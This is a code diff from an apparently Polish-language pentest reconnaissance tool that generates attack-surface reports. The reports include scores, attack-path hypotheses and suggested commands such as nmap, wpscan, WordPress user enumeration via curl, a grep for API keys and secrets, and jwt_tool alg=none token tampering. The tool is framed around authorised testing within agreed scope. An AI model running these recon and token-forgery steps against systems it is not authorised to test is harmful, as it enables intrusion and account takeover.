+  if (f.pageInfo?.sourceMaps?.length || f.htmlSecrets?.some(x => /eyJ|jwt|token|api[_-]?key/i.test(x)) || f.cookieIssues?.some(x => /jwt/i.test(x))) add(72, "Sekrety w JS/source mapach i tokeny (JWT/API)", [f.pageInfo?.sourceMaps?.length ? `${f.pageInfo.sourceMaps.length} source maps` : "", f.htmlSecrets?.length ? `${f.htmlSecrets.length} podejrzanych sekretów` : "", f.cookieIssues?.some(x => /jwt/i.test(x)) ? "JWT w cookies" : ""].filter(Boolean).join(" · "), "Kod źródłowy z mapy lub wyciekły token ujawnia endpointy, logikę autoryzacji i sekrety; słaby JWT (alg=none, słaby sekret, brak weryfikacji podpisu) pozwala podszyć się pod innego użytkownika.", "pobierz .map z HTTP history · grep -rE 'api[_-]?key|secret|token|password' · gitleaks dir . · jwt_tool <token> -M at (alg none / słaby sekret) tylko na własnym tokenie testowym", "HTTP history → pobierz mapę/JS przez proxy i przeszukaj; dla JWT: Repeater z podmienionym tokenem (alg=none, zmieniony claim rola/sub) — porównaj status i dane odpowiedzi.", "zredagowany fragment mapy/sekretu + lista URL-i; dla JWT: token przed i po modyfikacji oraz odpowiedź serwera.");
+  if ((f.technologies || []).some(t => /wordpress|woocommerce/i.test(t.name)) || f.wpChecks?.length) add(66, "WordPress — wtyczki, motywy i endpointy REST", (f.wpChecks?.length ? `${f.wpChecks.length} komponentów, nieaktualne: ${f.wpChecks.filter(c => c.outdated).length}` : "WordPress wykryty w technologiach") + (f.wpChecks?.filter(c => c.outdated).length ? ` (${f.wpChecks.filter(c => c.outdated).slice(0, 5).map(c => c.slug).join(", ")})` : ""), "Nieaktualna wtyczka/motyw lub otwarty endpoint (xmlrpc, enumeracja użytkowników, REST) bywa drogą do uploadu plików, SQLi albo przejęcia konta administratora.", `wpscan --url ${f.httpFinalUrl || `https://${host}/`} --enumerate vp,vt,u --plugins-detection mixed --api-token <token> (opcjonalnie) · curl -sk ${f.httpFinalUrl || `https://${host}/`}/wp-json/wp/v2/users · curl -skI ${f.httpFinalUrl || `https://${host}/`}/xmlrpc.php`, "Repeater: sprawdź /wp-json/wp/v2/users (enumeracja), /xmlrpc.php (POST system.listMethods), ?author=1 (redirect do loginu), ścieżki wtyczek z ?ver=; payloady tylko z CVE dopasowanego do wersji.", "lista wtyczek/motywów z wersjami (z ?ver= lub readme.txt) + odpowiedź z ujawnionymi użytkownikami/endpointem.");
+  if (f.pageInfo?.forms || f.openAdminPanels?.length || f.pageInfo?.passwordForms) add(64, "Logowanie, rejestracja i zarządzanie kontem", `${f.pageInfo?.forms || 0} formularzy${f.pageInfo?.passwordForms ? ` (z hasłem: ${f.pageInfo.passwordForms})` : ""}${f.openAdminPanels?.length ? ` · panele: ${f.openAdminPanels.slice(0, 5).join(", ")}` : ""}`, "Brak rate-limitu/lockoutu, enumeracja kont po komunikatach błędów, słaby reset hasła (brak ważności/jednorazowości tokenu, wyciek tokenu w Referer) albo brak MFA pozwalają przejąć konto bez łamania hasła.", `curl -skIL ${f.httpFinalUrl || `https://${host}/`} · przechwyć żądania logowania/resetu hasła w Burpie · sprawdź /forgot-password, /reset-password, /register`, "Intercept + Repeater: porównaj komunikaty dla istniejącego i nieistniejącego konta, usuń/zmień token CSRF, sprawdź, czy token resetu jest jednorazowy i wygasa, czy w odpowiedzi nie ma danych konta; Sequence/Intruder z małą listą tylko dla testu rate-limitu w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE).", "żądanie i odpowiedź pokazujące enumerację/brak limitowania/ponowne użycie tokenu resetu (dwa żądania tym samym tokenem).");
+
   if (!paths.length) add(20, "Punkt wyjścia pentestera (baseline) — brak wyraźnych sygnałów w danych pasywnych", "Źródła nie zwróciły podatności, portów ani technologii (lub host jest silnie filtrowany)", "Brak danych nie oznacza bezpieczeństwa — celem jest zbudowanie własnej mapy aplikacji i wersji.", `nmap -sV -Pn -p 80,443,22,3389 ${host} · whatweb https://${host}/ · curl -skI https://${host}/ · dig +short A/AAAA/MX/TXT/NS ${f.baseDomain || host}`, "Burp: Target → Scope → Add, Proxy → HTTP history, przejdź stronę ręcznie; Site map → crawl; Repeater na każdy parametr.", "banner/wersja, nagłówki, mapa endpointów i formularzy, certyfikat TLS");
   paths.sort((a, b) => b.score - a.score);
   return paths.slice(0, 10).map((p, i) => `${i + 1}. ${p.html}`).join("<br><br>");
@@ -10173,18 +10326,80 @@ function burpWhatCanIDo(f: Facts): string {
   add("Zbierz dowody i przygotuj raport", "Logger++ (filtry statusów/rozmiarów), Save items, kopiuj jako curl, oznaczanie kolorami", "spójny, powtarzalny materiał dowodowy dla każdego ustalenia", "żądanie + odpowiedź + czas + konto testowe + komenda terminala");
   return lines.join("\n");
 }
+
+/** Interpretacja oceny powierzchni ataku (A–F / 0–100) prostym językiem: co to znaczy dla pentestera i właściciela. */
+function surfaceScoreMeaning(score: number): string {
+  const g = surfaceGradeOf(score);
+  const pentest = score >= 80 ? "bardzo dużo jak na pentestera — masa wektorów wejścia, szybko znajdziesz coś do potwierdzenia; najpierw jednak ustal z właścicielem priorytety i nie rozpraszaj się na drobiazgach."
+    : score >= 60 ? "dużo — kilka poważnych sygnałów (KEV/CVE, ryzykowne porty, panele, sekrety); skup się na 2–3 najmocniejszych ścieżkach z sekcji niżej, zamiast testować wszystko naraz."
+    : score >= 40 ? "średnio — powierzchnia jest ograniczona, ale są konkretne tropy; warto je potwierdzić, zanim przejdziesz do szerokiego fuzzingu."
+    : score >= 20 ? "mało — niewiele sygnałów pasywnych; więcej da Ci ręczne mapowanie aplikacji w Burpie (endpointy, formularze, autoryzacja) niż szukanie znanych CVE."
+    : "bardzo mało — brak wyraźnych sygnałów z danych pasywnych; to nie znaczy „bezpieczny cel”, tylko że musisz zbudować obraz celu sam (nmap -sV, whatweb, Burp Site map).";
+  const owner = score >= 60 ? "Dla właściciela: to sygnał, żeby najpierw zamknąć ekspozycję (panele, bazy, KEV) i zaplanować poprawki w krótkim terminie — nie czekać na pełny audyt."
+    : score >= 40 ? "Dla właściciela: do ogarnięcia w normalnym cyklu poprawek; warto przejść listę rekomendacji z sekcji „Rekomendacje naprawcze”."
+    : "Dla właściciela: bieżące utrzymanie i monitoring wystarczą, ale regularnie powtarzaj skan (zmiany infrastruktury potrafią szybko podnieść ocenę).";
+  return `OCENA ${g.grade} ${score}/100 — ${g.label}. Dla pentestera: ${pentest} ${owner}`;
+}
+
+/** Szybki przegląd celu: zielone wskaźniki z opisem po ludzku + pierwszy ruch. */
+function quickOverviewHtml(f: Facts): string {
+  const host = f.hostname || f.ip || "cel";
+  const score = f.surfaceScore ?? 0;
+  const grade = f.surfaceGrade || surfaceGradeOf(score).grade;
+  const items: string[] = [];
+  const confT = (f.takeoverDetails || []).filter(d => d.state === "confirmed").length;
+  const dangT = (f.takeoverDetails || []).filter(d => d.state === "dangling").length;
+  const critPorts = (f.portDetails || []).filter(p => portInfo(p.port).risk === "critical").length;
+  const highPorts = (f.portDetails || []).filter(p => portInfo(p.port).risk === "high").length;
+  const eolN = (f.eolStatus || []).filter(e => !e.supported).length;
+  const wpStale = (f.wpChecks || []).filter(c => c.outdated).length;
+  const item = (label: string, cls: string, desc: string) => items.push(`<div style="margin:4px 0"><span class="badge ${cls}">${esc(label)}</span> <span style="color:#4ade80">${esc(desc)}</span></div>`);
+  if (f.surfaceScore !== undefined) item(`ocena ${grade} · ${score}/100`, score >= 80 ? "critical" : score >= 60 ? "high" : score >= 40 ? "medium" : "info", score >= 60 ? "dużo powierzchni — zacznij od KEV/CVE i ekspozycji usług" : score >= 40 ? "średnia powierzchnia — kilka konkretnych tropów do sprawdzenia" : "mała powierzchnia pasywna — zbuduj mapę celu ręcznie w Burpie");
+  if (f.kevCves?.length) item(`KEV: ${f.kevCves.length}`, "critical", `CVE aktywnie wykorzystywane w sieci: ${f.kevCves.slice(0, 4).join(", ")} — potwierdź wersję i sprawdź PoC`);
+  if (confT) item(`takeover: ${confT}`, "critical", "potwierdzone przejęcie subdomeny — zgłoś natychmiast, odzyskaj zasób lub usuń CNAME");
+  else if (dangT) item(`dangling CNAME: ${dangT}`, "high", "osierocone rekordy CNAME/NS — kandydaci do przejęcia subdomeny");
+  if (critPorts) item(`porty krytyczne: ${critPorts}`, "critical", "usługi o krytycznym ryzyku (bazy, API, panele) wystawione publicznie");
+  else if (highPorts) item(`porty wysokiego ryzyka: ${highPorts}`, "high", "usługi administracyjne/zdalnego dostępu — sprawdź uwierzytelnienie i wersję");
+  if (f.openAdminPanels?.length) item(`panele admin: ${f.openAdminPanels.length}`, "high", `publiczne panele/logowania: ${f.openAdminPanels.slice(0, 4).join(", ")} — MFA, allowlist, polityka haseł`);
+  if (f.htmlSecrets?.length) item(`sekrety w HTML: ${f.htmlSecrets.length}`, "high", "potencjalne klucze/tokeny widoczne dla każdego gościa — zweryfikuj i zrotuj");
+  if (eolN) item(`EOL: ${eolN}`, "medium", "wersje bez poprawek bezpieczeństwa — priorytet dla CVE");
+  if (wpStale) item(`WP do aktualizacji: ${wpStale}`, "medium", "nieaktualne wtyczki/motywy WordPress — częsty wektor wejścia");
+  if (f.dnsblListed?.length) item(`DNSBL: ${f.dnsblListed.length}`, "medium", "wpisy na listach reputacji — możliwy spam/kompromitacja, sprawdź logi");
+  if (f.corsIssues?.length) item(`CORS: ${f.corsIssues.length}`, "medium", "błędna konfiguracja CORS — test w Repeaterze z obcym Origin");
+  if (f.exposures?.length) item(`ujawnione ścieżki: ${f.exposures.length}`, "high", `wrażliwe pliki/ścieżki dostępne publicznie: ${f.exposures.slice(0, 3).map(e => e.path).join(", ")}`);
+  if (f.cveDetails?.length) item(`CVE: ${f.cveDetails.length}`, (f.cveDetails || []).some(c => (c.cvss || 0) >= 9) ? "high" : "info", `dopasowane podatności${(f.cveDetails || []).some(c => (c.cvss || 0) >= 9) ? " (w tym krytyczne CVSS ≥ 9)" : ""} — szczegóły w sekcji Podatności`);
+  const firstMove = f.kevCves?.length ? `potwierdź wersję usługi z KEV (${f.kevCves[0]}) bannerem nmap -sV, potem nieinwazyjny check/PoC w labie.`
+    : f.exposures?.length ? `sprawdź ujawnioną ścieżkę ${f.exposures[0].path} w Repeaterze/curl i zgłoś właścicielowi (nie pobieraj danych hurtowo).`
+    : confT || dangT ? "sprawdź rekordy CNAME/NS kandydatów do takeover (dig) i potwierdź własność zasobu hostingowego."
+    : critPorts ? "dla portów krytycznych potwierdź banner/wersję (nmap -sV) i sprawdź, czy usługa wymaga uwierzytelnienia."
+    : (f.httpFinalUrl || f.webUrls?.length) ? "ustaw Scope w Burpie, przejdź aplikację ręcznie i sprawdź autoryzację endpointów z JS oraz formularze logowania."
+    : "wykonaj nmap -sV, whatweb i curl -skI, potem zmapuj aplikację w Burpie.";
+  return `<div style="line-height:1.6">${items.join("")}<div style="margin-top:6px"><b>Pierwszy ruch:</b> <span style="color:#4ade80">${esc(firstMove)}</span></div><div style="margin-top:2px;color:#4ade80">Cel: ${esc(host)} · szczegóły i komendy w sekcjach poniżej · wszystko wyłącznie w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE).</div></div>`;
+}
 function buildAttackSurface(f: Facts): Card | null {
   const rows: Row[] = [];
   const add = (k: string, v: unknown, html = false) => { if (v === undefined || v === null || v === "") return; rows.push({ k, v: String(v), html }); };
   add("Cel", [f.hostname, f.ip].filter(Boolean).join(" / "));
   if (f.surfaceScore !== undefined) {
     const g = surfaceGradeOf(f.surfaceScore);
-    add("Powierzchnia ataku", `Ocena ${f.surfaceGrade || g.grade} — ${g.label} · ${f.surfaceScore}/100\nBrane pod uwagę: takeover, AXFR, KEV/CVE, ryzykowne porty, nagłówki, DNSBL, CORS, ujawnienia w nagłówkach.`);
+    add("Powierzchnia ataku", `${surfaceScoreMeaning(f.surfaceScore)}\nBrane pod uwagę: takeover, AXFR, KEV/CVE, ryzykowne porty, nagłówki, DNSBL, CORS, ujawnienia w nagłówkach, EOL i nieaktualny WordPress. Ocena jest wskazówką priorytetów, nie wyrokiem — szczegóły w sekcjach poniżej.`);
   }
   add("📡 Pokrycie darmowych źródeł (bez kluczy API) — co zwróciło dane w tym skanie", freeSourceCoverageLines(f));
   add("🧠 Brief operacyjny — co wiemy o celu i od czego zacząć (dla pentestera)", attackSurfaceBrief(f));
   add("🛣️ Najbardziej obiecujące ścieżki ataku (dane → hipoteza → narzędzie → Burp → dowód)", attackPathsHtml(f), true);
-  add("📖 Jak czytać tę kartę — przewodnik pentestera", "Czytaj od góry: ocena powierzchni, szybki przegląd i podsumowanie wykonawcze mówią, jak bardzo cel wystawia się na atak; inwentarz i dowody to twarde fakty pasywnego rekonesansu (hipotezy, nie dowód podatności). 🧰 Arsenał i ⌨️ Komendy terminalowe to konkretne narzędzia i komendy do potwierdzenia ustaleń na żywo, sekcja 🧪 Burp Suite prowadzi testy webowe krok po kroku, a 🎯 Kolejność działań układa pracę od największego wpływu (najpierw własność DNS/usługi i znane exploity z PoC, potem ekspozycja usług, na końcu fuzzing webowy). Dowód to zapisana odpowiedź narzędzia (banner, check, Repeater) z komendą i czasem wykonania — wszystko wyłącznie w uzgodnionym zakresie (RoE).");
+  add("📖 Jak czytać tę kartę — przewodnik pentestera", [
+    "1. Najpierw góra karty: „Powierzchnia ataku” (ocena A–F i /100 z wyjaśnieniem), „Szybki przegląd celu” i „Podsumowanie wykonawcze” mówią, jak bardzo cel wystawia się na atak i od czego zacząć. Zielone wskaźniki to sygnały, nie dowody podatności.",
+    "2. „Brief operacyjny” to streszczenie wiedzy o celu i plan pierwszych 15 minut — przeczytaj go przed dotknięciem jakiegokolwiek narzędzia.",
+    "3. „Najbardziej obiecujące ścieżki ataku” to gotowe hipotezy: dane z celu → hipoteza → narzędzie/komenda → użycie Burpa → dowód. Zacznij od pierwszej (najwyżej ocenionej), potem schodź niżej.",
+    "4. „Inwentarz celu” i „Zmiany od poprzedniego skanu” to twarde fakty pasywnego rekonesansu: hosty, porty, usługi, domeny, certyfikaty. Zmiany pokazują, co pojawiło się od ostatniego skanu — nowe porty/CVE/panele traktuj jak świeże ryzyko.",
+    "5. „Interpretacja pentesterska” tłumaczy, co każdy sygnał oznacza w praktyce (co można z tym zrobić i jak szybko zareagować).",
+    "6. Sekcje techniczne: „Porty/usługi” (z opisem ryzyka i komendami weryfikacji), „Aplikacja webowa” (nagłówki, cookies, formularze, endpointy, źródła ryzyka), „DNS, subdomeny i TLS”, „Podatności i exploity” (CVE, KEV, EPSS, zweryfikowane linki PoC, exploit matrix), „OSINT i reputacja”.",
+    "7. „Komendy terminalowe” i „Arsenał Kali Linux” to konkretne narzędzia z przyciskiem „Kopiuj”, opisem co robi, jak czytać wynik i jaki dowód zapisać — dobrane do sygnałów tego celu.",
+    "8. „Burp Suite” (konfiguracja, co można zrobić, BApps, playbook per ustalenie, gotowe szkice Raw do Repeatera) prowadzi testy webowe krok po kroku. „Plan testów per technologia”, „OWASP Top 10”, „MITRE ATT&CK” i „Łańcuchy ataku” podpowiadają, co i czym sprawdzić dla wykrytego stosu.",
+    "9. „Dowody (evidence)” podpowiada, co zapisać jako dowód; „Rekomendacje naprawcze” i „Kolejność działań pentestera” układają pracę od największego wpływu. „Bezpieczeństwo testów PoC” i „Metodologia” opisują zasady i ograniczenia.",
+    "10. Dowód = zapisana komenda/żądanie + czas wykonania + zredagowana odpowiedź (banner, nagłówek, wynik check, para żądań z Repeatera). Bez tego ustalenie jest tylko hipotezą.",
+    "Zasady: pracuj wyłącznie w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE); najpierw odczyt i potwierdzenie wersji, dopiero potem PoC (najlepiej w labie/kopii); zapisuj wszystko na bieżąco; krytyczne ustalenia zgłaszaj właścicielowi od razu, nie na końcu raportu.",
+  ].join("\n"));
   if (f.surfaceScore !== undefined && f.surfaceScore > 0) {
     const pts: Array<[string, number]> = [];
     const confN = (f.takeoverDetails || []).filter(d => d.state === "confirmed").length;
@@ -10239,18 +10454,7 @@ function buildAttackSurface(f: Facts): Card | null {
       + `Kolejność pracy pentestera: najpierw własność DNS/usługi (takeover, AXFR), potem znane podatności z dostępnym PoC (KEV/CVE + wersje), dalej ekspozycja usług i paneli, na końcu wektory aplikacyjne (formularze, endpointy, CORS/cookies). Szczegóły i komendy: sekcje poniżej oraz karta Priorytety.`;
     add("📋 Podsumowanie wykonawcze", summary);
     {
-      const chips: string[] = [];
-      const scoreCls = (f.surfaceScore || 0) >= 80 ? "critical" : (f.surfaceScore || 0) >= 60 ? "high" : (f.surfaceScore || 0) >= 40 ? "medium" : "info";
-      if (f.surfaceScore !== undefined) chips.push(`<span class="badge ${scoreCls}">ocena ${esc(f.surfaceGrade || surfaceGradeOf(f.surfaceScore).grade)} · ${f.surfaceScore}/100</span>`);
-      if (f.kevCves?.length) chips.push(`<span class="badge critical">KEV: ${f.kevCves.length}</span>`);
-      if (confirmedT) chips.push(`<span class="badge critical">takeover: ${confirmedT}</span>`);
-      else if (danglingT) chips.push(`<span class="badge high">dangling CNAME: ${danglingT}</span>`);
-      if (critPorts) chips.push(`<span class="badge critical">porty krytyczne: ${critPorts}</span>`);
-      if (f.openAdminPanels?.length) chips.push(`<span class="badge high">panele admin: ${f.openAdminPanels.length}</span>`);
-      if (f.htmlSecrets?.length) chips.push(`<span class="badge high">sekrety w HTML: ${f.htmlSecrets.length}</span>`);
-      if (eolN) chips.push(`<span class="badge medium">EOL: ${eolN}</span>`);
-      if (f.dnsblListed?.length) chips.push(`<span class="badge medium">DNSBL: ${f.dnsblListed.length}</span>`);
-      if (chips.length > 1) add("📊 Szybki przegląd celu", chips.join(" "), true);
+      add("📊 Szybki przegląd celu — co pokazują dane i od czego zacząć", quickOverviewHtml(f), true);
     }
     const inv: string[] = [];
     inv.push(`Host/IP/PTR: ${[f.hostname, f.ip, f.ptr].filter(Boolean).join(" · ") || "—"}`);
@@ -10275,8 +10479,27 @@ function buildAttackSurface(f: Facts): Card | null {
     if (f.allocation || f.allocationName) inv.push(`Alokacja RIR: ${[f.allocation, f.allocationName].filter(Boolean).join(" · ")}${f.rir ? ` · ${f.rir}` : ""}`);
     if (f.abuse?.length || f.riskScore !== undefined || f.risk?.length) inv.push(`Reputacja/abuse (RDAP): ${[f.abuse?.length ? `abuse ${f.abuse.slice(0, 3).join(", ")}` : "", f.riskScore !== undefined ? `risk score ${f.riskScore}` : "", f.risk?.length ? `flagi: ${f.risk.slice(0, 5).join(", ")}` : ""].filter(Boolean).join(" · ")}`);
     if (f.baseDomain && f.baseDomain !== f.hostname) inv.push(`Domena bazowa: ${f.baseDomain}`);
+    {
+      const counts: string[] = [];
+      if (f.openPorts?.length) counts.push(`porty otwarte: ${f.openPorts.length}${f.portDetails?.length ? ` (z wersją: ${f.portDetails.filter(p => p.version).length})` : ""}`);
+      if (f.webUrls?.length) counts.push(`adresy web: ${f.webUrls.length}`);
+      if (f.entryPoints?.length) counts.push(`punkty wejścia: ${f.entryPoints.length}`);
+      if (f.discoveredSubdomains?.length) counts.push(`subdomeny z CT/OSINT: ${f.discoveredSubdomains.length}`);
+      if (f.technologies?.length) counts.push(`technologie: ${f.technologies.length}${f.technologies.some(t => t.version) ? ` (z wersją: ${f.technologies.filter(t => t.version).length})` : ""}`);
+      if (f.nameservers?.length) counts.push(`NS: ${f.nameservers.length}`);
+      if (f.mxRecords?.length) counts.push(`MX: ${f.mxRecords.length}`);
+      if (f.cveDetails?.length || f.cves?.length) counts.push(`CVE: ${f.cveDetails?.length || f.cves?.length}`);
+      if (counts.length) inv.unshift(`Podsumowanie liczbowe: ${counts.join(" · ")}`);
+    }
     if (inv.length > 1) add("🗂️ Inwentarz celu (hosty i usługi)", inv.join("\n"));
-    if (f.scanDelta) add("🔄 Zmiany od poprzedniego skanu (porównanie lokalne)", f.scanDelta);
+    if (f.scanDelta) {
+      const deltaText = f.scanDelta;
+      const freshRisk = /Nowe otwarte porty|Nowe CVE|Nowe KEV|Nowe dangling|Nowe panele|Nowe wersje po EOL|Nowo nieaktualne/.test(deltaText);
+      const deltaNote = freshRisk
+        ? "Dla pentestera: nowe elementy od poprzedniego skanu to świeże ryzyko — sprawdź je w pierwszej kolejności (nowy port = nowa usługa do nmap -sV; nowe CVE/KEV = nowy wektor; nowy panel/takeover = natychmiastowa eskalacja). Jeśli zmiana jest nieoczekiwana, ustal z właścicielem, czy to planowany wdrożenie, czy incydent."
+        : "Dla pentestera: brak nowych portów/CVE/KEV/paneli od poprzedniego skanu — możesz kontynuować plan z poprzedniej iteracji; zamknięte porty lub wyjaśnione takeover potwierdzają, że poprawki działają. Brak zmian nie zwalnia z ponownego potwierdzenia wersji na żywo.";
+      add("🔄 Zmiany od poprzedniego skanu (porównanie lokalne)", `${deltaText}\n${deltaNote}`);
+    }
     {
       const interp: string[] = [];
       if (confirmedT) interp.push("Potwierdzone przejęcie subdomeny = atakujący może podstawić treść pod zaufaną domeną (phishing, zaufanie cookies) — odzyskaj zasób hostingowy albo usuń rekord DNS natychmiast.");
@@ -10292,7 +10515,17 @@ function buildAttackSurface(f: Facts): Card | null {
       if (f.dnsblListed?.length) interp.push("Wpisy DNSBL zwykle oznaczają wcześniejsze nadużycia (spam, kompromitacja, otwarte proxy) — skoreluj z logami poczty i serwera, zanim wnioskujesz o delistę.");
       if (f.otxMalwareCount) interp.push("Powiązania malware w OTX mogą oznaczać zainfekowany host albo współdzielone IP hostingowe — sprawdź procesy i ruch wychodzący, zanim nazwiesz to infekcją.");
       if (f.corsIssues?.length || f.cookieIssues?.length) interp.push("CORS i flagi cookies same w sobie rzadko są wejściem, ale ułatwiają kradzież sesji i XSS — testuj je w Burpie dopiero po wektorach z PoC.");
-      if (interp.length) add("🧭 Interpretacja pentesterska (co to oznacza w praktyce)", interp.slice(0, 6).map(line => `• ${line}`).join("\n"));
+      if (f.exposures?.length) interp.push(`Ujawnione wrażliwe ścieżki/pliki (${f.exposures.length}) to gotowa informacja dla atakującego bez zgadywania — .env/.git/backup/actuator często zawierają sekrety lub dane dostępowe; potwierdź ścieżkę i zgłoś natychmiast, nie pobierając danych.`);
+      if (f.pageInfo?.sourceMaps?.length) interp.push("Publiczne source mapy ujawniają kod źródłowy i strukturę aplikacji — to skrót do endpointów, logiki autoryzacji i czasem sekretów; wyłącz je na produkcji.");
+      if (f.pageInfo?.endpoints?.length || f.pageInfo?.params?.length) interp.push("Endpointy i parametry z JS to mapa wejść do aplikacji — testuj autoryzację obiektową (IDOR/BOLA) i walidację po stronie serwera, bo frontend nie jest zabezpieczeniem.");
+      if (f.pageInfo?.forms || f.openAdminPanels?.length) interp.push("Formularze logowania i panele to cel credential stuffingu i ataków na sesję — sprawdź MFA, rate-limit/lockout, komunikaty błędów bez enumeracji kont i rotację cookies po logowaniu.");
+      if (f.commonSubdomains?.length || f.discoveredSubdomains?.length) interp.push("Subdomeny i historyczne hosty (CT/OSINT) to często staging, panele i zapomniane środowiska z luźniejszymi zabezpieczeniami — każdą żywą nazwę zweryfikuj osobno, zanim uznasz ją za część produkcji.");
+      if (f.securityScore !== undefined && f.securityScore < 75) interp.push(`Nagłówki bezpieczeństwa ${f.securityScore}%: to nie jest samo w sobie wejście, ale brak CSP/HSTS/clickjackingu ułatwia wykorzystanie innych błędów (XSS, MITM, osadzanie strony) — wdrażaj je równolegle z poprawkami aplikacji.`);
+      if (f.httpMethods?.some(m => ["PUT", "DELETE", "TRACE", "CONNECT"].includes(m))) interp.push(`Metody HTTP (${f.httpMethods.join(", ")}) poza GET/POST/HEAD/OPTIONS rozszerzają powierzchnię zapisu i diagnostyki — sprawdź w Repeaterze na spokojnym zasobie, czy nie przechodzą bez uwierzytelnienia.`);
+      if (f.sriIssues?.length || f.mixedContent?.length) interp.push("Brak SRI lub mixed content to ryzyko łańcucha dostaw/MITM: podmiana skryptu zewnętrznego lub zasobu po HTTP może oddać atakującemu wykonanie JS w kontekście ofiary.");
+      if (f.otxPulses || f.dnsblListed?.length || f.torRelay) interp.push("Sygnały reputacyjne (OTX, DNSBL, Tor) opisują kontekst zagrożenia wokół celu/IP — nie są dowodem podatności; koreluj je z datami, logami i pamiętając o współdzielonym hostingu.");
+      if (!interp.length) interp.push("Dane pasywne nie pokazały wyraźnego, pojedynczego wektora wejścia — nie oznacza to, że cel jest bezpieczny. Najwięcej da teraz ręczne mapowanie aplikacji (Burp) i potwierdzenie wersji usług (nmap -sV), a potem testy dopasowane do wykrytego stosu.");
+      add("🧭 Interpretacja pentesterska (co to oznacza w praktyce)", interp.map(line => `• ${line}`).join("\n"));
     }
   }
 
@@ -10326,11 +10559,11 @@ function buildAttackSurface(f: Facts): Card | null {
     {
       const checkTips: Array<[RegExp, string]> = [
         [/web|aplikacj/i, "web/aplikacje: potwierdź banner i wersję (nmap -sV, whatweb), metody HTTP i nagłówki; vhosty testuj osobno nagłówkiem Host."],
-        [/zdalny|remote/i, "zdalny dostęp (SSH/RDP/VNC): sprawdź metody logowania, MFA i politykę haseł; próbę logowania wykonuj tylko kontami testowymi w RoE."],
+        [/zdalny|remote/i, "zdalny dostęp (SSH/RDP/VNC): sprawdź metody logowania, MFA i politykę haseł; próbę logowania wykonuj tylko kontami testowymi w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE)."],
         [/baz|cache|danych/i, "bazy/cache: czy wymagają uwierzytelnienia (banner + połączenie własnym kontem testowym); anonimowy dostęp = krytyczna ekspozycja, zgłoś od razu."],
         [/docker|kubernetes|devops|orkiestrac/i, "DevOps/kontenery: sprawdź anonimowy dostęp do API (bezpieczne GET wersji/list) — odczyt bez logowania to wyciek informacji o infrastrukturze."],
         [/windows|active directory|samba|smb/i, "Windows/SMB: listowanie udziałów bez logowania (smbclient -N) i podpisywanie SMB; enumerację użytkowników ogranicz do odczytu."],
-        [/poczta|mail|smtp|imap|pop/i, "poczta: banner, STARTTLS, SPF/DKIM/DMARC (karta poczty) oraz czy serwer nie jest otwartym relay (test tylko w RoE)."],
+        [/poczta|mail|smtp|imap|pop/i, "poczta: banner, STARTTLS, SPF/DKIM/DMARC (karta poczty) oraz czy serwer nie jest otwartym relay (test tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE))."],
         [/dns|infrastrukt/i, "DNS/infrastruktura: wersja, recursion i AXFR (dig) — szczegóły w sekcji DNS/subdomeny/TLS."],
         [/monitor|zarządz|management/i, "monitoring/zarządzanie: czy panele wymagają logowania; anonimowe metryki (np. /metrics) traktuj jako wyciek informacji."],
         [/vpn|proxy/i, "VPN/proxy: wersja serwisu i metody tunelowania; sprawdź, czy proxy nie jest otwarte dla internetu."],
@@ -10350,7 +10583,7 @@ function buildAttackSurface(f: Facts): Card | null {
         3389: "RDP(3389): NLA i wersja z nmap -sV; MFA/VPN zamiast publicznej ekspozycji.",
         5900: "VNC(5900): czy wymaga hasła (banner) — publiczny VNC traktuj jak otwartą konsolę.",
         111: "RPCbind(111): rpcinfo -p — usługi RPC nie powinny być wystawione na zewnątrz.",
-        161: "SNMP(161): odczyt sysDescr jako dowód wersji; community strings testuj tylko w RoE/labie.",
+        161: "SNMP(161): odczyt sysDescr jako dowód wersji; community strings testuj tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE) lub w labie.",
         1433: "MSSQL(1433): nmap -sV (wersja) + czy wymaga uwierzytelnienia Windows/SQL; publiczny MSSQL bez uwierzytelnienia to krytyczna ekspozycja.",
         1521: "Oracle(1521): banner listenera z wersją; ogranicz do sieci aplikacji/VPN.",
         5984: "CouchDB(5984): GET / bez logowania pokazuje wersję i nazwę bazy — odczyt bez uwierzytelnienia = krytyczna ekspozycja.",
@@ -10483,18 +10716,23 @@ function buildAttackSurface(f: Facts): Card | null {
     web.push(`Linki zewnętrzne: ${f.externalLinks.length} · hosty: ${hosts.slice(0, 15).join(", ")}`);
   }
   if (f.externalHosts?.length) web.push(`Zewnętrzne hosty linków (${f.externalHosts.length}): ${f.externalHosts.slice(0, 15).join(", ")}${f.externalHosts.length > 15 ? " …" : ""}`);
-  if (f.pageInfo?.endpoints?.length) web.push("Pentester (endpointy/API): każdy endpoint z JS sprawdź w Burpie pod kątem autoryzacji (podmiana tokenu), IDOR (zmiana ID obiektu) i walidacją typów/argumentów — najpierw odczyt, zapis tylko w RoE.");
+  if (f.pageInfo?.endpoints?.length) web.push("Pentester (endpointy/API): każdy endpoint z JS sprawdź w Burpie pod kątem autoryzacji (podmiana tokenu), IDOR (zmiana ID obiektu) i walidacją typów/argumentów — najpierw odczyt, zapis tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE).");
   if (f.pageInfo?.forms) web.push(`Pentester (formularze: ${f.pageInfo.forms}${f.pageInfo.passwordForms ? `, w tym ${f.pageInfo.passwordForms} z hasłem` : ""}): przy logowaniu/rejestracji sprawdź HTTPS, metodę POST, token CSRF, komunikaty błędów bez enumeracji kont oraz limity prób (lockout/rate-limit) — w Burp Intercept/Repeater.`);
   if (f.pageInfo?.sourceMaps?.length) web.push("Pentester (source maps): pobierz mapę z HTTP history, odtwórz strukturę modułów i przeszukaj źródła pod endpointy oraz sekrety (gitleaks) — source mapa to kod źródłowy ujawniony publicznie.");
   if (f.sriIssues?.length) web.push("Pentester (SRI): skrypty zewnętrzne bez integrity to ryzyko łańcucha dostaw — przy podmianie takiego skryptu przeglądarka wykona dowolny JS na stronie.");
   if (f.mixedContent?.length) web.push("Pentester (mixed content): zasoby HTTP na stronie HTTPS da się podmienić po drodze (MITM) — wskaż je właścicielowi jako priorytet migracji na HTTPS.");
   if (f.pageInfo?.externalScriptHosts?.length) web.push(`Pentester (zależności zewnętrzne: ${f.pageInfo.externalScriptHosts.slice(0, 6).join(", ")}): zweryfikuj, czy każdy host skryptów jest potrzebny i zaufany (inwentarz zależności zewnętrznych).`);
